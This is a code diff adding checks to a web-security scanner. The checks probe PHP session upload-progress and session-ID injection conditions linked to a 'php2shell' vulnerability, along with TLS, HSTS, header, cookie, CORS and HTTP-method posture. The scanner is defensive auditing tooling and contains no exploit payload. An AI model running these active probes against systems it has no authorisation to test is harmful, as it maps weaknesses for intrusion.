+    elif accepted:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="info",
+            severity="info",
+            summary=(
+                "The multipart probe was accepted, but session upload-progress state is not "
+                "observable from the response. Treat this as inconclusive, not a confirmation."
+            ),
+            evidence=evidence,
+            recommendation=(
+                "Confirm from server configuration whether session.upload_progress.enabled is On. "
+                "Patch PHP regardless."
+            ),
+            duration_ms=duration,
+        )
+    else:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="unknown",
+            severity="info",
+            summary=f"The probe returned HTTP {status}; exposure could not be determined.",
+            evidence=evidence,
+            recommendation="Check the endpoint path and server configuration.",
+            duration_ms=duration,
+        )
+    return check, {"sid": sid, "accepted": accepted, "reflected": reflected}
+
+
+def check_session_id_injection(target: Target, probe_path: str) -> Check:
+    started = time.monotonic()
+    sid = "vv" + secrets.token_hex(12)
+    url = target.base_url + probe_path
+    response = request_once(
+        "POST",
+        url,
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        data=f"PHPSESSID={sid}",
+        timeout=8.0,
+        verify_tls=target.verify_tls,
+    )
+    duration = int((time.monotonic() - started) * 1000)
+    body = response["body"] or ""
+    set_cookie = response["headers"].get("Set-Cookie", "")
+    reflected = sid in body or sid in set_cookie
+    evidence = {
+        "url": url,
+        "status": response["status"],
+        "sid_reflected": sid in body,
+        "set_cookie": set_cookie,
+        "body_snippet": body[:500],
+        "error": response["error"],
+    }
+    if not response["ok"]:
+        return Check(
+            id="session_id_injection",
+            title="Session ID injection via POST body",
+            status="unknown",
+            severity="info",
+            summary="The session-ID probe could not be completed.",
+            evidence=evidence,
+            recommendation="Retry from a reachable network position.",
+            duration_ms=duration,
+        )
+    if reflected:
+        return Check(
+            id="session_id_injection",
+            title="Session ID injection via POST body",
+            status="warn",
+            severity="high",
+            summary=(
+                "The target accepted a PHPSESSID supplied in the POST body and reflected or "
+                "used it. This indicates session.use_only_cookies is disabled or bypassable."
+            ),
+            evidence=evidence,
+            recommendation=(
+                "Set session.use_only_cookies=On and session.use_strict_mode=On. "
+                "Apply the PHP patch and restart workers."
+            ),
+            duration_ms=duration,
+        )
+    return Check(
+        id="session_id_injection",
+        title="Session ID injection via POST body",
+        status="pass",
+        severity="info",
+        summary="The target did not reflect or visibly accept a POST-body session ID.",
+        evidence=evidence,
+        recommendation="Keep session.use_only_cookies=On.",
+        duration_ms=duration,
+    )
+
+
+def check_session_exposure(target: Target, meta: dict[str, Any]) -> Check:
+    spec = vulnerability_spec("php2shell")
+    assessment = assess_php_version(meta.get("php_version"), spec)
+    sapi_family = classify_sapi(str(meta.get("sapi", "")))
+    cookies = [str(cookie) for cookie in meta.get("set_cookie", [])]
+    php_cookies = [cookie for cookie in cookies if "phpsessid" in cookie.lower()]
+    body_signal = "phpsessid" in str(meta.get("body_head", "")).lower()
+    observed = bool(php_cookies) or body_signal
+    flags = {
+        "secure": any("secure" in cookie.lower() for cookie in php_cookies),
+        "httponly": any("httponly" in cookie.lower() for cookie in php_cookies),
+        "samesite": any("samesite" in cookie.lower() for cookie in php_cookies),
+    }
+    evidence = {
+        "php_session_observed": observed,
+        "php_cookies": php_cookies,
+        "body_signal": body_signal,
+        "flags": flags,
+        "sapi_family": sapi_family,
+        "affected": assessment["affected"],
+    }
+    if observed and assessment["status"] == "fail" and sapi_family == "fpm":
+        return Check(
+            id="session_exposure",
+            title="PHP session state exposure",
+            status="warn",
+            severity="high",
+            summary=(
+                "A PHP session is observable on an affected FPM deployment. This matches the "
+                "conditions required for the published worker-state chain; it is not an exploit confirmation."
+            ),
+            evidence=evidence,
+            recommendation=str(
+                spec.get("recommendations", {}).get(
+                    "interim",
+                    "Restrict multipart request bodies, disable session.upload_progress where possible, and patch PHP.",
+                )
+            ),
+        )
+    if observed:
+        return Check(
+            id="session_exposure",
+            title="PHP session state exposure",
+            status="info",
+            severity="info",
+            summary=(
+                "A PHP session is observable. Session-dependent chains may apply even when the "
+                "runtime version is fixed or the SAPI is not FPM."
+            ),
+            evidence=evidence,
+            recommendation="Review session cookie flags and application-level file-inclusion sinks.",
+        )
+    return Check(
+        id="session_exposure",
+        title="PHP session state exposure",
+        status="info",
+        severity="info",
+        summary=(
+            "No PHP session cookie was observed on the scanned path. This does not rule out "
+            "session use on other endpoints."
+        ),
+        evidence=evidence,
+        recommendation="Confirm session usage from application behavior or server configuration.",
+    )
+
+
+def classify_sapi(sapi: str) -> str:
+    lowered = (sapi or "").lower()
+    if "mod_php" in lowered or "apache2handler" in lowered:
+        return "mod_php"
+    if "fpm" in lowered or "cgi" in lowered or "litespeed" in lowered:
+        return "fpm"
+    return "unknown"
+
+
+def check_deployment(target: Target, meta: dict[str, Any]) -> Check:
+    version = meta.get("php_version")
+    sapi = meta.get("sapi", "unknown")
+    spec = vulnerability_spec("php2shell")
+    assessment = assess_php_version(version, spec)
+    cves = vulnerability_cve_ids("php2shell")
+    session_observed = any("phpsessid" in str(cookie).lower() for cookie in meta.get("set_cookie", []))
+    session_observed = session_observed or "phpsessid" in str(meta.get("body_head", "")).lower()
+    evidence = {
+        "php_version": version,
+        "sapi": sapi,
+        "sapi_family": classify_sapi(sapi),
+        "php_session_observed": session_observed,
+        "affected": assessment["affected"],
+        "affected_range": assessment["range"],
+        "fixed_version": assessment["fixed_version"],
+        "cves": cves,
+    }
+    if assessment["status"] == "pass":
+        return Check(
+            id="deployment",
+            title="SAPI and deployment exposure",
+            status="pass",
+            severity="info",
+            summary=f"PHP {version} on {sapi} is at or above the configured fixed release.",
+            evidence=evidence,
+            recommendation=str(
+                spec.get("recommendations", {}).get(
+                    "fixed", "Keep PHP updated and confirm every worker is running the patched binary."
+                )
+            ),
+        )
+    if assessment["status"] == "unknown":
+        return Check(
+            id="deployment",
+            title="SAPI and deployment exposure",
+            status="unknown",
+            severity="info",
+            summary="The PHP version could not be identified, so deployment exposure is unconfirmed.",
+            evidence=evidence,
+            recommendation="Confirm the runtime version and SAPI from server inventory or phpinfo.",
+        )
+    risk_key = classify_sapi(sapi)
+    risks = spec.get("deployment_risks", {})
+    risk = risks.get(risk_key) or risks.get("unknown", {})
+    severity = str(risk.get("severity", "high"))
+    summary = str(risk.get("summary", "Affected PHP was detected; treat the deployment as exposed."))
+    if risk_key == "fpm":
+        summary += (
+            " A PHP session cookie was observed on this path."
+            if session_observed
+            else " Session use was not observed on this path, but other endpoints may still start sessions."
+        )
+    return Check(
+        id="deployment",
+        title="SAPI and deployment exposure",
+        status="fail" if severity == "critical" else "warn",
+        severity=severity,
+        summary=summary,
+        evidence=evidence,
+        recommendation=str(risk.get("recommendation", assessment["recommendation"])),
+        confidence="medium",
+    )
+
+
+def _get_header(headers: dict[str, str], name: str) -> str:
+    wanted = name.lower()
+    for key, value in headers.items():
+        if key.lower() == wanted:
+            return value
+    return ""
+
+
+RESTRICTED_STATUSES = {401, 403, 407, 429, 502, 503, 504}
+CHALLENGE_HEADERS = ("cf-mitigated", "x-sucuri-id", "x-akamai-transformed")
+CHALLENGE_MARKERS = (
+    "just a moment",
+    "attention required! | cloudflare",
+    "request unsuccessful. incapsula",
+    "_cf_chl_opt",
+)
+
+
+def _restricted_reason(status: Any, headers: dict[str, str] | None = None, body: str = "") -> str:
+    try:
+        code = int(status or 0)
+    except (TypeError, ValueError):
+        code = 0
+    for name in CHALLENGE_HEADERS:
+        if _get_header(headers or {}, name):
+            return f"challenge header {name}"
+    if code in RESTRICTED_STATUSES:
+        return f"HTTP {code}"
+    text = str(body or "").lower()
+    if any(marker in text for marker in CHALLENGE_MARKERS):
+        return "challenge page"
+    return ""
+
+
+def _https_redirect(meta: dict[str, Any]) -> str:
+    try:
+        status = int(meta.get("status") or 0)
+    except (TypeError, ValueError):
+        return ""
+    if status not in {301, 302, 303, 307, 308}:
+        return ""
+    location = _get_header(meta.get("headers") or {}, "Location")
+    if not location:
+        return ""
+    destination = urljoin(str(meta.get("url") or ""), location)
+    return destination if urlsplit(destination).scheme.lower() == "https" else ""
+
+
+def check_tls(target: Target, meta: dict[str, Any]) -> Check:
+    if target.scheme == "https":
+        return Check(
+            id="tls",
+            title="Encrypted transport",
+            status="pass",
+            severity="info",
+            summary="The target is served over HTTPS.",
+            evidence={"scheme": target.scheme, "certificate_verified": target.verify_tls},
+            recommendation="Keep TLS termination patched and disable legacy protocol versions.",
+        )
+    destination = _https_redirect(meta)
+    if destination:
+        return Check(
+            id="tls",
+            title="Encrypted transport",
+            status="warn",
+            severity="low",
+            summary="The plain HTTP endpoint redirects to HTTPS.",
+            evidence={
+                "scheme": target.scheme,
+                "url": meta.get("url", ""),
+                "redirect": destination,
+            },
+            recommendation="Keep the redirect and enable HSTS on the HTTPS endpoint.",
+        )
+    return Check(
+        id="tls",
+        title="Encrypted transport",
+        status="fail",
+        severity="high",
+        summary="The target is served over plain HTTP; traffic can be intercepted or modified.",
+        evidence={"scheme": target.scheme, "url": meta.get("url", "")},
+        recommendation="Redirect all HTTP traffic to HTTPS and enable HSTS on the secure endpoint.",
+    )
+
+
+def check_hsts(target: Target, meta: dict[str, Any]) -> Check:
+    headers = meta.get("headers") or {}
+    value = _get_header(headers, "Strict-Transport-Security")
+    if target.scheme != "https":
+        return Check(
+            id="hsts",
+            title="HTTP Strict Transport Security",
+            status="info",
+            severity="info",
+            summary="HSTS is not applicable because the target is not served over HTTPS.",
+            evidence={"scheme": target.scheme, "value": value},
+            recommendation="Serve the target over HTTPS before enabling HSTS.",
+        )
+    if not value:
+        return Check(
+            id="hsts",
+            title="HTTP Strict Transport Security",
+            status="warn",
+            severity="medium",
+            summary="The HTTPS response does not set Strict-Transport-Security.",
+            evidence={"value": ""},
+            recommendation="Add Strict-Transport-Security with a max-age of at least six months.",
+        )
+    match = re.search(r"max-age=(\d+)", value, re.IGNORECASE)
+    age = int(match.group(1)) if match else 0
+    includes_subdomains = "includesubdomains" in value.lower()
+    if age >= 15552000 and includes_subdomains:
+        return Check(
+            id="hsts",
+            title="HTTP Strict Transport Security",
+            status="pass",
+            severity="info",
+            summary="HSTS is enabled with a six-month or longer max-age.",
+            evidence={"value": value, "max_age": age, "include_subdomains": True},
+            recommendation="Keep the policy in place and consider preloading the domain.",
+        )
+    if age >= 15552000:
+        return Check(
+            id="hsts",
+            title="HTTP Strict Transport Security",
+            status="warn",
+            severity="low",
+            summary="HSTS is enabled, but subdomains are not included.",
+            evidence={"value": value, "max_age": age, "include_subdomains": False},
+            recommendation="Add includeSubDomains once every subdomain is HTTPS-only.",
+        )
+    return Check(
+        id="hsts",
+        title="HTTP Strict Transport Security",
+        status="warn",
+        severity="medium",
+        summary="HSTS is present but its max-age is shorter than six months.",
+        evidence={"value": value, "max_age": age},
+        recommendation="Increase max-age to at least 15552000 seconds.",
+    )
+
+
+def _weak_header(name: str, value: str) -> str:
+    lowered = (value or "").strip().lower()
+    if name == "Content-Security-Policy":
+        if "unsafe-inline" in lowered or "unsafe-eval" in lowered:
+            return "allows unsafe-inline or unsafe-eval"
+    elif name == "X-Frame-Options":
+        if lowered not in {"deny", "sameorigin"}:
+            return "is not DENY or SAMEORIGIN"
+    elif name == "X-Content-Type-Options":
+        if lowered != "nosniff":
+            return "is not nosniff"
+    elif name == "Referrer-Policy":
+        if lowered not in {
+            "no-referrer",
+            "same-origin",
+            "strict-origin",
+            "strict-origin-when-cross-origin",
+        }:
+            return "uses a permissive policy"
+    elif name == "Permissions-Policy" and not lowered:
+        return "is empty"
+    return ""
+
+
+TLS_PROBE_VERSIONS = (
+    ("TLS 1.3", ssl.TLSVersion.TLSv1_3),
+    ("TLS 1.2", ssl.TLSVersion.TLSv1_2),
+    ("TLS 1.1", ssl.TLSVersion.TLSv1_1),
+    ("TLS 1.0", ssl.TLSVersion.TLSv1),
+)
+LEGACY_TLS_VERSIONS = {"TLS 1.0", "TLS 1.1"}
+
+
+def _budget_timeout(default: float) -> float | None:
+    budget = getattr(_BUDGET_STATE, "current", None)
+    if budget is None:
+        return default
+    remaining = budget.deadline - time.monotonic()
+    if remaining <= 0:
+        return None
+    return min(default, max(0.1, remaining))
+
+
+def _probe_tls_version(
+    ip: str,
+    port: int,
+    host: str,
+    version: ssl.TLSVersion,
+    timeout: float,
+) -> tuple[bool, str]:
+    try:
+        context = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+        context.minimum_version = version
+        context.maximum_version = version
+        try:
+            context.set_ciphers("DEFAULT:@SECLEVEL=0")
+        except ssl.SSLError:
+            pass
+        with socket.create_connection((ip, port), timeout=timeout) as raw:
+            with context.wrap_socket(raw, server_hostname=host) as tls:
+                return True, tls.version() or "unknown"
+    except (OSError, ssl.SSLError, ValueError) as exc:
+        return False, str(exc)
+
+
+def check_tls_protocols(target: Target) -> Check:
+    if target.scheme != "https":
+        return Check(
+            id="tls_protocols",
+            title="TLS protocol support",
+            status="info",
+            severity="info",
+            summary="TLS protocol probing is not applicable to a plain HTTP target.",
+            evidence={"scheme": target.scheme},
+            recommendation="Serve the target over HTTPS before reviewing protocol support.",
+        )
+    accepted: list[str] = []
+    errors: dict[str, str] = {}
+    probed_ip = ""
+    deadline_hit = False
+    for ip in target.ips[:4]:
+        probed_ip = ip
+        for label, version in TLS_PROBE_VERSIONS:
+            timeout = _budget_timeout(4.0)
+            if timeout is None:
+                errors["deadline"] = "scan deadline exceeded"
+                deadline_hit = True
+                break
+            ok, detail = _probe_tls_version(ip, target.port, target.host, version, timeout)
+            if ok:
+                accepted.append(label)
+            else:
+                errors.setdefault(label, detail[:200])
+        if accepted or deadline_hit:
+            break
+    if not accepted:
+        stopped = deadline_hit
+        return Check(
+            id="tls_protocols",
+            title="TLS protocol support",
+            status="unknown",
+            severity="info",
+            summary=(
+                "TLS protocol probing stopped at the scan deadline."
+                if stopped
+                else "No TLS protocol version could be negotiated."
+            ),
+            evidence={"ip": probed_ip, "errors": errors},
+            recommendation=(
+                "Rerun the scan to complete the protocol matrix."
+                if stopped
+                else "Confirm that the endpoint is reachable from the scanner and accepts TLS."
+            ),
+            confidence="low",
+        )
+    legacy = [label for label in accepted if label in LEGACY_TLS_VERSIONS]
+    if legacy:
+        return Check(
+            id="tls_protocols",
+            title="TLS protocol support",
+            status="fail",
+            severity="high",
+            summary="The endpoint still accepts legacy " + ", ".join(legacy) + ".",
+            evidence={"ip": probed_ip, "accepted": accepted, "errors": errors},
+            recommendation="Disable TLS 1.0 and TLS 1.1 and require TLS 1.2 or newer.",
+            confidence="medium",
+        )
+    if deadline_hit:
+        return Check(
+            id="tls_protocols",
+            title="TLS protocol support",
+            status="unknown",
+            severity="info",
+            summary="TLS protocol probing stopped at the scan deadline.",
+            evidence={"ip": probed_ip, "accepted": accepted, "errors": errors},
+            recommendation="Rerun the scan to complete the protocol matrix.",
+            confidence="low",
+        )
+    summary = "Accepted TLS versions: " + ", ".join(accepted) + "."
+    if "TLS 1.3" not in accepted:
+        summary += " TLS 1.3 was not accepted."
+    return Check(
+        id="tls_protocols",
+        title="TLS protocol support",
+        status="pass",
+        severity="info",
+        summary=summary,
+        evidence={"ip": probed_ip, "accepted": accepted, "errors": errors},
+        recommendation="Require TLS 1.2 or newer and keep legacy protocol versions disabled.",
+        confidence="medium",
+    )
+
+
+def check_tls_certificate(target: Target) -> Check:
+    if target.scheme != "https":
+        return Check(
+            id="tls_certificate",
+            title="TLS certificate posture",
+            status="info",
+            severity="info",
+            summary="TLS certificate checks are not applicable to a plain HTTP target.",
+            evidence={"scheme": target.scheme},
+            recommendation="Serve the target over HTTPS with a valid certificate.",
+        )
+    if target.tls_verification_error:
+        return Check(
+            id="tls_certificate",
+            title="TLS certificate posture",
+            status="fail",
+            severity="high",
+            summary="The HTTPS certificate could not be verified.",
+            evidence={
+                "error": target.tls_verification_error,
+                "host": target.host,
+                "ips": target.ips,
+                "verified": False,
+            },
+            recommendation=(
+                "Install a certificate that matches the hostname and chains to a trusted "
+                "certificate authority before exposing the service."
+            ),
+        )
+    context = ssl.create_default_context()
+    if not target.verify_tls:
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+    last_error = ""
+    budget = getattr(_BUDGET_STATE, "current", None)
+    for ip in target.ips:
+        remaining = None
+        if budget is not None:
+            remaining = budget.deadline - time.monotonic()
+            if remaining <= 0:
+                last_error = "scan deadline exceeded"
+                break
+        timeout = 6.0 if remaining is None else min(6.0, max(0.1, remaining))
+        try:
+            with socket.create_connection((ip, target.port), timeout=timeout) as raw:
+                with context.wrap_socket(raw, server_hostname=target.host) as tls:
+                    certificate = tls.getpeercert() or {}
+                    protocol = tls.version() or "unknown"
+                    cipher = tls.cipher() or ("unknown", "", 0)
+                    cipher_name, _, cipher_bits = cipher
+                    expires_at = certificate.get("notAfter")
+                    expires_in = None
+                    if expires_at:
+                        try:
+                            expires_in = int(
+                                (ssl.cert_time_to_seconds(expires_at) - time.time()) // 86400
+                            )
+                        except (TypeError, ValueError):
+                            expires_in = None
+                    evidence = {
+                        "ip": ip,
+                        "protocol": protocol,
+                        "cipher": cipher_name,
+                        "cipher_bits": cipher_bits,
+                        "verified": target.verify_tls,
+                        "expires_at": expires_at,
+                        "expires_in_days": expires_in,
+                        "subject": certificate.get("subject", ()),
+                        "issuer": certificate.get("issuer", ()),
+                        "subject_alt_names": certificate.get("subjectAltName", ()),
+                    }
+                    if protocol in {"SSLv2", "SSLv3", "TLSv1", "TLSv1.1"}:
+                        return Check(
+                            id="tls_certificate",
+                            title="TLS certificate posture",
+                            status="fail",
+                            severity="high",
+                            summary=f"The endpoint negotiated legacy {protocol}.",
+                            evidence=evidence,
+                            recommendation="Disable legacy protocol versions and require TLS 1.2 or newer.",
+                        )
+                    if expires_in is not None and expires_in < 0:
+                        return Check(
+                            id="tls_certificate",
+                            title="TLS certificate posture",
+                            status="fail",
+                            severity="high",
+                            summary="The TLS certificate has expired.",
+                            evidence=evidence,
+                            recommendation="Renew and deploy the certificate immediately.",
+                        )
+                    if cipher_bits and cipher_bits < 128:
+                        return Check(
+                            id="tls_certificate",
+                            title="TLS certificate posture",
+                            status="fail",
+                            severity="high",
+                            summary=f"The endpoint negotiated a weak cipher ({cipher_name}).",
+                            evidence=evidence,
+                            recommendation="Disable weak ciphers and prefer AEAD suites.",
+                        )
+                    if expires_in is not None and expires_in < 30:
+                        return Check(
+                            id="tls_certificate",
+                            title="TLS certificate posture",
+                            status="warn",
+                            severity="medium",
+                            summary=f"The TLS certificate expires in {expires_in} days.",
+                            evidence=evidence,
+                            recommendation="Renew the certificate before it expires.",
+                        )
+                    summary = f"TLS certificate is valid ({protocol}"
+                    if expires_in is not None:
+                        summary += f", expires in {expires_in} days"
+                    summary += ")."
+                    return Check(
+                        id="tls_certificate",
+                        title="TLS certificate posture",
+                        status="pass",
+                        severity="info",
+                        summary=summary,
+                        evidence=evidence,
+                        recommendation="Keep certificate renewal and protocol policy automated.",
+                    )
+        except (OSError, ssl.SSLError) as exc:
+            last_error = str(exc)
+    return Check(
+        id="tls_certificate",
+        title="TLS certificate posture",
+        status="unknown",
+        severity="info",
+        summary="The TLS certificate could not be inspected.",
+        evidence={"error": last_error, "ips": target.ips},
+        recommendation="Confirm that the HTTPS endpoint is reachable from the scanner.",
+    )
+
+
+def check_security_headers(target: Target, meta: dict[str, Any]) -> Check:
+    redirect = _https_redirect(meta) if target.scheme != "https" else ""
+    if redirect:
+        return Check(
+            id="security_headers",
+            title="Security header baseline",
+            status="info",
+            severity="info",
+            summary="Security headers were not evaluated on the redirecting HTTP response.",
+            evidence={"redirect": redirect, "scheme": target.scheme},
+            recommendation="Review the header policy on the HTTPS endpoint.",
+        )
+    headers = meta.get("headers") or {}
+    recommended = [
+        ("Content-Security-Policy", "Define a restrictive Content-Security-Policy."),
+        ("X-Frame-Options", "Set X-Frame-Options to DENY or SAMEORIGIN."),
+        ("X-Content-Type-Options", "Set X-Content-Type-Options to nosniff."),
+        ("Referrer-Policy", "Set Referrer-Policy to strict-origin-when-cross-origin or stricter."),
+        ("Permissions-Policy", "Disable browser features the application does not use."),
+    ]
+    if target.scheme == "https":
+        recommended.insert(1, ("Strict-Transport-Security", "Enable HSTS on every HTTPS response."))
+    present: list[str] = []
+    missing: list[str] = []
+    weak: dict[str, str] = {}
+    values: dict[str, str] = {}
+    for name, _ in recommended:
+        value = _get_header(headers, name)
+        if value:
+            present.append(name)
+            values[name] = value
+            problem = _weak_header(name, value)
+            if problem:
+                weak[name] = problem
+        else:
+            missing.append(name)
+    recs = {name: rec for name, rec in recommended}
+    missing_count = len(missing)
+    total = len(recommended)
+    if missing_count == 0 and not weak:
+        status, severity = "pass", "info"
+        summary = f"All {total} recommended security headers are present with acceptable values."
+    elif missing_count > 2:
+        status, severity = "fail", "medium"
+        summary = f"{missing_count} of {total} recommended security headers are missing."
+    elif missing_count:
+        status, severity = "warn", "low"
+        summary = f"{missing_count} of {total} recommended security headers are missing."
+    else:
+        status, severity = "warn", "low"
+        summary = f"{len(weak)} of {total} security headers use weak values."
+    recommendations = [recs[name] for name in missing[:3]]
+    recommendations.extend(
+        f"Strengthen {name}: {problem}." for name, problem in list(weak.items())[:2]
+    )
+    recommendation = " ".join(recommendations) or "Keep header policies reviewed as the app changes."
+    return Check(
+        id="security_headers",
+        title="Security header baseline",
+        status=status,
+        severity=severity,
+        summary=summary,
+        evidence={"present": present, "missing": missing, "weak": weak, "values": values},
+        recommendation=recommendation,
+    )
+
+
+SESSION_COOKIE_MARKERS = ("session", "sess", "sid", "auth", "login", "jwt", "remember")
+CSRF_COOKIE_MARKERS = ("csrf", "xsrf")
+
+
+def _session_cookie(name: str) -> bool:
+    lowered = (name or "").lower()
+    if any(marker in lowered for marker in CSRF_COOKIE_MARKERS):
+        return False
+    return any(marker in lowered for marker in SESSION_COOKIE_MARKERS)
+
+
+def check_cookies(target: Target, meta: dict[str, Any]) -> Check:
+    raw_cookies = meta.get("set_cookie") or []
+    if not raw_cookies:
+        return Check(
+            id="cookies",
+            title="Cookie security attributes",
+            status="info",
+            severity="info",
+            summary="No cookies were set by the landing page.",
+            evidence={"cookies": []},
+            recommendation="Apply Secure, HttpOnly and SameSite to every session cookie.",
+        )
+    cookies: list[dict[str, Any]] = []
+    insecure_secure: list[str] = []
+    insecure_http_only: list[str] = []
+    missing_same_site: list[str] = []
+    other_secure: list[str] = []
+    other_same_site: list[str] = []
+    for raw in raw_cookies:
+        parts = [part.strip() for part in str(raw).split(";")]
+        if not parts or not parts[0]:
+            continue
+        name = parts[0].split("=", 1)[0].strip() or "unnamed"
+        flags = {part.lower() for part in parts[1:]}
+        secure = "secure" in flags
+        http_only = "httponly" in flags
+        same_site = next((part for part in flags if part.startswith("samesite=")), "")
+        session_like = _session_cookie(name)
+        cookies.append(
+            {
+                "name": name,
+                "secure": secure,
+                "http_only": http_only,
+                "same_site": same_site.split("=", 1)[1] if "=" in same_site else "",
+                "session_like": session_like,
+            }
+        )
+        if target.scheme == "https" and not secure:
+            (insecure_secure if session_like else other_secure).append(name)
+        if not http_only and session_like:
+            insecure_http_only.append(name)
+        if not same_site:
+            (missing_same_site if session_like else other_same_site).append(name)
+    if insecure_secure or insecure_http_only:
+        problems = []
+        if insecure_secure:
+            problems.append(f"missing Secure on {', '.join(insecure_secure)}")
+        if insecure_http_only:
+            problems.append(f"missing HttpOnly on {', '.join(insecure_http_only)}")
+        status, severity = "fail", "medium"
+        summary = "Session cookies lack protections: " + "; ".join(problems) + "."
+    elif missing_same_site:
+        status, severity = "warn", "low"
+        summary = "Session cookies are missing an explicit SameSite attribute: " + ", ".join(missing_same_site) + "."
+    elif other_secure or other_same_site:
+        status, severity = "info", "info"
+        details = []
+        if other_secure:
+            details.append(f"missing Secure on {', '.join(other_secure)}")
+        if other_same_site:
+            details.append(f"missing SameSite on {', '.join(other_same_site)}")
+        summary = "Non-session cookies also lack protections: " + "; ".join(details) + "."
+    else:
+        status, severity = "pass", "info"
+        summary = "All cookies set on the landing page use Secure, HttpOnly and SameSite."
+    return Check(
+        id="cookies",
+        title="Cookie security attributes",
+        status=status,
+        severity=severity,
+        summary=summary,
+        evidence={
+            "cookies": cookies,
+            "non_session_issues": {"secure": other_secure, "same_site": other_same_site},
+            "values_redacted": True,
+        },
+        recommendation="Set Secure, HttpOnly and SameSite=Lax or Strict on session cookies.",
+    )
+
+
+def check_cors(target: Target, path: str) -> Check:
+    origin = "https://scanner.vulncult.invalid"
+    url = target.base_url + path
+    response = request_once(
+        "GET",
+        url,
+        headers={"Origin": origin, "Accept": "text/html,application/xhtml+xml,*/*"},
+        timeout=8.0,
+        verify_tls=target.verify_tls,
+    )
+    if not response["ok"]:
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="unknown",
+            severity="info",
+            summary="The CORS probe could not be completed.",
+            evidence={"url": url, "error": response["error"]},
+            recommendation="Retry from a reachable network position.",
+            duration_ms=response["elapsed_ms"],
+        )
+    restricted = _restricted_reason(
+        response["status"], response["headers"], response.get("body", "")
+    )
+    if restricted:
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="unknown",
+            severity="info",
+            summary=(
+                f"The CORS probe hit an access-control or challenge response ({restricted}); "
+                "no CORS conclusion was drawn."
+            ),
+            evidence={"url": url, "status": response["status"], "reason": restricted},
+            recommendation="Retry without a WAF challenge or authentication gate.",
+            duration_ms=response["elapsed_ms"],
+        )
+    acao = _get_header(response["headers"], "Access-Control-Allow-Origin")
+    acac = _get_header(response["headers"], "Access-Control-Allow-Credentials")
+    evidence = {"url": url, "origin_sent": origin, "allow_origin": acao, "allow_credentials": acac}
+    if not acao:
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="pass",
+            severity="info",
+            summary="No permissive CORS headers were returned for an external origin.",
+            evidence=evidence,
+            recommendation="Keep CORS allowlists narrow and never reflect arbitrary origins.",
+            duration_ms=response["elapsed_ms"],
+        )
+    if acao == origin and acac.lower() == "true":
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="fail",
+            severity="high",
+            summary="The target reflects an arbitrary origin while allowing credentials.",
+            evidence=evidence,
+            recommendation="Use a strict allowlist and never combine reflected origins with credentials.",
+            duration_ms=response["elapsed_ms"],
+        )
+    if acao == origin:
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="warn",
+            severity="high",
+            summary="The target reflects an arbitrary request origin in CORS responses.",
+            evidence=evidence,
+            recommendation="Replace runtime reflection with a fixed allowlist of trusted origins.",
+            duration_ms=response["elapsed_ms"],
+        )
+    if acao == "*" and acac.lower() == "true":
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="warn",
+            severity="low",
+            summary=(
+                "The target combines a wildcard CORS origin with credentials. "
+                "Browsers reject this combination, so it is a configuration defect rather "
+                "than a working credentialed bypass."
+            ),
+            evidence=evidence,
+            recommendation="Use a fixed origin allowlist whenever credentials are enabled.",
+            duration_ms=response["elapsed_ms"],
+        )
+    if acao == "*":
+        return Check(
+            id="cors",
+            title="Cross-origin resource sharing policy",
+            status="warn",
+            severity="low",
+            summary="The target allows any origin for this resource.",
+            evidence=evidence,
+            recommendation="Use a fixed allowlist unless the resource is intentionally public.",
+            duration_ms=response["elapsed_ms"],
+        )
+    return Check(
+        id="cors",
+        title="Cross-origin resource sharing policy",
+        status="pass",
+        severity="info",
+        summary=f"The target returned a restricted CORS origin ({acao}).",
+        evidence=evidence,
+        recommendation="Review the allowlist whenever origins or authentication change.",
+        duration_ms=response["elapsed_ms"],
+    )
+
+
+def check_http_methods(target: Target, path: str) -> Check:
+    url = target.base_url + path
+    response = request_once("OPTIONS", url, timeout=6.0, verify_tls=target.verify_tls)
+    allow = _get_header(response["headers"], "Allow")
+    evidence = {"url": url, "status": response["status"], "allow": allow, "error": response["error"]}
+    if not response["ok"]:
+        return Check(
+            id="http_methods",
+            title="HTTP method exposure",
+            status="unknown",
+            severity="info",
+            summary="The OPTIONS probe could not be completed.",
+            evidence=evidence,
+            recommendation="Retry from a reachable network position.",
+            duration_ms=response["elapsed_ms"],
+        )
+    restricted = _restricted_reason(
+        response["status"], response["headers"], response.get("body", "")
+    )
+    if restricted:
+        return Check(
+            id="http_methods",
+            title="HTTP method exposure",
+            status="unknown",
+            severity="info",
+            summary=(
+                f"The OPTIONS probe hit an access-control or challenge response ({restricted}); "
+                "no method conclusion was drawn."
+            ),
+            evidence={**evidence, "reason": restricted},
+            recommendation="Retry without a WAF challenge or authentication gate.",
+            duration_ms=response["elapsed_ms"],
+        )
+    methods = [method.strip().upper() for method in allow.split(",") if method.strip()]
+    if "TRACE" in methods:
+        return Check(
+            id="http_methods",
+            title="HTTP method exposure",
+            status="warn",
+            severity="medium",
+            summary="The server advertises the TRACE method.",
+            evidence={**evidence, "methods": methods},
+            recommendation="Disable TRACE at the web server or edge proxy.",
+            duration_ms=response["elapsed_ms"],
+        )
+    if methods:
+        return Check(
+            id="http_methods",
+            title="HTTP method exposure",
+            status="pass",
+            severity="info",
+            summary="Advertised methods: " + ", ".join(methods) + ".",
+            evidence={**evidence, "methods": methods},
+            recommendation="Disable methods the application does not require.",
+            duration_ms=response["elapsed_ms"],
+        )
+    return Check(
+        id="http_methods",
+        title="HTTP method exposure",
+        status="info",
+        severity="info",
+        summary="The OPTIONS response did not advertise an Allow header.",
+        evidence=evidence,
+        recommendation="Verify the edge proxy restricts unused HTTP methods.",
+        duration_ms=response["elapsed_ms"],
+    )
+
+
+def check_server_disclosure(target: Target, meta: dict[str, Any]) -> Check:
+    headers = meta.get("headers") or {}
+    banners: dict[str, str] = {}
+    for name in ("Server", "X-Powered-By", "X-AspNet-Version", "X-Generator"):
+        value = _get_header(headers, name)
+        if value:
+            banners[name] = value
